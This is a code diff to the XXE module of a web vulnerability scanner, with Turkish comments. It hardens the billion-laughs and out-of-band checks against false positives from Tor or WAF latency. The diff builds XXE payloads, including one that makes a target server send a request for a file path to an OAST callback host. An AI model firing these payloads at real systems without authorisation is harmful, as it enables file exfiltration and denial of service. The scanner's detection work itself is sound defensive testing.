@@ -8,7 +8,7 @@ from dataclasses import dataclass, field
 from typing import Dict, List, Optional, Set, Tuple
 from urllib.parse import urlencode, urlparse, parse_qsl, urlunparse, urljoin, quote
 
-from .base import BaseScanner
+from .base import BaseScanner, response_seconds
 from websecure.core.utils.net import is_static_asset
 
 
@@ -1188,19 +1188,34 @@ class XXEScanner(BaseScanner):
         )
         t0 = time.time()
         resp = _post_xml_payload(self.session, url, xml, timeout=10)
-        elapsed = time.time() - t0
         if resp is None:
             return
-        body = (resp.text or "")[:500]
-        if elapsed > 5 or len(body) > 1000:
+        elapsed = response_seconds(resp, time.time() - t0)
+        text = resp.text or ""
+        # Kanıt 1 (kesin): genişlemiş varlık yanıtta — 15 "lol" ardışık yalnız
+        # parser &lol2;'yi açınca oluşur (yükün kendisinde bu dizi yok).
+        if "lol" * 15 in text:
             self.add(bucket, {
                 "type": "XXE — Nested Entity Expansion (DoS Risk)",
                 "severity": "High",
                 "url": url,
-                "evidence": (
-                    f"Response took {elapsed:.2f}s, body {len(body)} bytes — "
-                    "entity expansion suspected (Billion Laughs variant)"
-                ),
+                "evidence": f"Genişlemiş varlık yanıtta: …{text[text.find('lol' * 15):][:80]}…",
+            })
+            return
+        # Kanıt 2 (zaman): sunucu süresi DTD'siz aynı istekten belirgin uzun.
+        # Eskiden duvar saati > 5 sn yetiyordu → Tor gecikmesi sahte High.
+        if elapsed is None or elapsed <= 5:
+            return
+        t1 = time.time()
+        ctrl = _post_xml_payload(self.session, url, '<?xml version="1.0"?><root>lol</root>', timeout=10)
+        ctrl_el = response_seconds(ctrl, time.time() - t1) if ctrl is not None else None
+        if ctrl_el is not None and elapsed - ctrl_el > 4:
+            self.add(bucket, {
+                "type": "XXE — Nested Entity Expansion (DoS Risk)",
+                "severity": "Medium",
+                "url": url,
+                "evidence": (f"Varlıklı istek {elapsed:.2f}s, DTD'siz kontrol {ctrl_el:.2f}s "
+                             "(sunucu süresi) — genişleme maliyeti şüphesi"),
             })
 
     # -------------------------------------------------------------------------
@@ -1301,8 +1316,16 @@ class XXEScanner(BaseScanner):
     # -------------------------------------------------------------------------
 
     def _test_oob_http_exfil(self, url: str, bucket: str):
-        """HTTP OOB exfiltration attempt — timing-based detection."""
-        oob_host = self.config.oast.dns_domain or _OOB_HOST
+        """HTTP OOB sızdırma yükü — kanıt OAST (interactsh) HTTP etkileşimidir.
+
+        Eskiden "istek > 2.5 sn sürdü" = High bulgu yazılıyordu: Tor/WAF altında
+        her istek bunu geçer (sahte High). Süre sunucunun dışarı bağlandığını
+        göstermez; geri çağrıyı oast_verification fazı raporlar. Canlı OAST alanı
+        yoksa yük gözlenemez → gönderilmez."""
+        from websecure.core.payloads import get_active_oob_domain
+        oob_host = get_active_oob_domain() or ""
+        if not oob_host:
+            return
         token = random_string(8)
         for fpath in _XXE_TARGET_FILES[:2]:
             exfil_url = f"http://{oob_host}/xxe?d={token}&f={fpath.replace('/', '_')}"
@@ -1315,23 +1338,9 @@ class XXEScanner(BaseScanner):
                 ']>'
                 '<root><data>test</data></root>'
             )
-            t0 = time.time()
-            resp = _post_xml_payload(self.session, url, xml, timeout=10)
-            elapsed = time.time() - t0
-            if resp and elapsed > 2.5:
-                self.add(bucket, {
-                    "type": "XXE — HTTP OOB Exfiltration (Timing)",
-                    "severity": "High",
-                    "url": url,
-                    "payload_target": fpath,
-                    "evidence": (
-                        f"HTTP OOB attempt took {elapsed:.1f}s — "
-                        f"server may have contacted {oob_host}"
-                    ),
-                    "note": "Confirm OOB request in your OAST/listener logs",
-                })
-                logger.info(f"[XXE] OOB HTTP timing hint at {url}, delay={elapsed:.1f}s")
-                return
+            _post_xml_payload(self.session, url, xml, timeout=10)
+        logger.info(f"[XXE] OOB HTTP sızdırma yükleri gönderildi ({url}) — "
+                    f"geri çağrı oast_verification fazında raporlanır")
 
 
 # =============================================================================
